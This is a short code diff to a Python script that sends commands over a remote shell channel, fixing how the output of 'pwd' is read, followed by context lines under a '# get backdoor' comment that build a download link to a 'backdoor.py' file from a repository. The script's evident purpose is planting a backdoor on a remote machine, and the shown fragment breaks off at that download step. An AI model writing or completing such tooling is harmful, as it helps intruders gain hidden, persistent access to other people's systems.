@@ -33,8 +33,10 @@ try:
     time.sleep(2)
 
     shell_channel.send(b"cd ../../bin\n")
-    working_directory = shell_channel.send(f"pwd\n")
-    print(f"Working directory: {working_directory}")
+
+    shell_channel.send("pwd\n")
+    output = shell_channel.recv(4096).decode()
+    print(output)
 
     # get backdoor
     backdoor_link = f"{repo_path}/main/backdoor.py\n"
